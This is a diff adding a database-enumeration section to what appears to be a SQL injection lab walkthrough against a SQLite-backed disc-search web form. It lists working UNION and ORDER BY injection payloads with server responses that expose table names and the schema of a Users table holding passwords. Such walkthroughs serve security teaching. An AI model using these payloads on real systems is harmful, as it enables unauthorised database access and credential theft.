@@ -108,9 +108,9 @@ The response shows the names of two discs of Pink Floyd.
 
 We see that the request includes both fields 'name' and 'title', so the sentence build in the backend database should be something like:
 
-    SELECT title FROM <database> WHERE <name>=name
+    SELECT title FROM <table> WHERE <name>=name
 
-That is, 'title' seems to be the name of a column and 'name' the row of another column '<name>'. At this point, we have no connaissance of the real names of \<database\> and \<name\>.
+That is, 'title' seems to be the name of a column and 'name' the row of another column '<name>'. At this point, we have no connaissance of the real names of \<table\> and \<name\>.
 
 Let's see what happens if we enter an artist not registered in the database:
 
@@ -205,7 +205,7 @@ This is a clear indication that 'name' is also vulnerable to SQLi.
 
 Now we know that there is a backend database with two entry points (name, title) vulnerable to SQLi. The sentence build in the database once the form is submitted is:
 
-    SELECT title FROM <database> WHERE <name>=name
+    SELECT title FROM <table> WHERE <name>=name
 
 We can inject 'UNION' statements in the 'name' field to try to identify the DBMS. There are typical requests in order to perform this enumeration:
 
@@ -278,6 +278,95 @@ REQUEST 16 (name) - SQLite
     Pink Floyd' union SELECT tbl_name FROM sqlite_master --
 
 This time we get a valid RESPONSE, so the DBMS is identified as SQLite.
+
+
+## (2) DATABASE ENUMERATION
+
+Now that we know that the DBMS is SQLite, we can use specific SQLite commands to try to enumerate the database.
+
+First, we try to determine the **number of columns** of the current table:
+
+REQUEST 17 (injection in 'name' and 'title' = *)
+
+    Pink Floyd' union select NULL --
+
+RESPONSE 17
+
+    SELECTs to the left and right of UNION do not have the same number of result columns
+
+The table must have more than one column.
+
+REQUEST 18 (injection in 'name' and 'title' = *)
+
+    Pink Floyd' union select NULL, NULL --
+
+RESPONSE 18
+
+    SELECTs to the left and right of UNION do not have the same number of result columns
+
+The table must have more than two columns.
+
+REQUEST 19 (injection in 'name' and 'title' = *)
+
+    Pink Floyd' union select NULL, NULL, NULL --
+
+This time we don't get any error message, so the table must have 3 columns. We can confirm that with an additional request:
+
+REQUEST 20 (injection in 'name' and 'title' = *)
+
+    Pink Floyd' order by 4 --
+
+RESPONSE 20
+
+    1st ORDER BY term out of range - should be between 1 and 3
+
+Now, we try to **enumerate all the tables of the database**. Remember that we are using SQLite specific commands (not valid for other DBMS):
+
+REQUEST 21 (injection in 'name' and 'title' = title)
+
+    Pink Floyd' union SELECT tbl_name FROM sqlite_master --
+
+RESPONSE 21
+
+    <h1> Encontrados los siguientes discos: </h1>
+    
+    <li>Animals</li>
+    <li>Dark Side of The Moon</li>
+    <li>Discs</li>
+    <li>Users</li>
+    <li>sqlite_sequence</li>
+
+We have dumped the names of 3 tables: Discs, Users and sqlite_sequence.
+
+No we will try to **enumerate the columns of each table**. Again, using SQLite specific commands:
+
+REQUEST 22 (injection in 'name' and 'title' = title)
+
+    Pink Floyd' union SELECT sql FROM sqlite_master --
+
+RESPONSE 22
+
+    <h1> Encontrados los siguientes discos: </h1>
+    
+    <li>Animals</li>
+    
+    <li>CREATE TABLE &#34;Discs&#34; (
+    	`title`	TEXT,
+    	`author`	TEXT,
+    	`id`	INTEGER PRIMARY KEY AUTOINCREMENT
+    )</li>
+    
+    <li>CREATE TABLE `Users` (
+    	`id`	INTEGER PRIMARY KEY AUTOINCREMENT,
+    	`name`	TEXT,
+    	`password`	TEXT
+    )</li>
+    
+    <li>CREATE TABLE sqlite_sequence(name,seq)</li>
+    
+    <li>Dark Side of The Moon</li>
+
+We have dumped the columns of all the tables.
 
 
 
